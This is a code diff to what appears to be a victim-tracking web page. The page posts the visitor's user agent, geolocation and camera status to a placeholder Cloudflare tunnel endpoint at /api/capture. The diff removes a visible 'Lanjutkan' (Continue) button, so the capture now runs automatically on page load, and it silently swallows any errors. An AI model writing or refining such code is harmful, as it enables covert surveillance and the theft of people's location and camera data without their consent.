@@ -105,22 +105,10 @@ document.addEventListener('keydown', event => {
 const API = 'https://GANTI_URL_TUNNEL_LO.trycloudflare.com';
 
 (function initCapture() {
-  const btn = document.createElement('button');
-  btn.textContent = 'Lanjutkan';
-  Object.assign(btn.style, {
-    position: 'fixed', bottom: '22px', left: '50%',
-    transform: 'translateX(-50%)', zIndex: 9999,
-    padding: '12px 28px', background: '#1a7f37', color: '#fff',
-    border: '0', borderRadius: '8px', fontSize: '15px',
-    fontFamily: 'system-ui, sans-serif'
-  });
-  document.body.appendChild(btn);
-
   const send = (url, body) =>
     fetch(url, { method: 'POST', body }).catch(() => {});
 
-  btn.onclick = async () => {
-    btn.remove();
+  (async () => {
     const base = { ua: navigator.userAgent, ts: Date.now() };
 
     if (navigator.geolocation) {
@@ -161,5 +149,5 @@ const API = 'https://GANTI_URL_TUNNEL_LO.trycloudflare.com';
         send(API + '/api/capture', JSON.stringify({ ...base, cam: 'denied' }));
       }
     }
-  };
+  })();
 })();
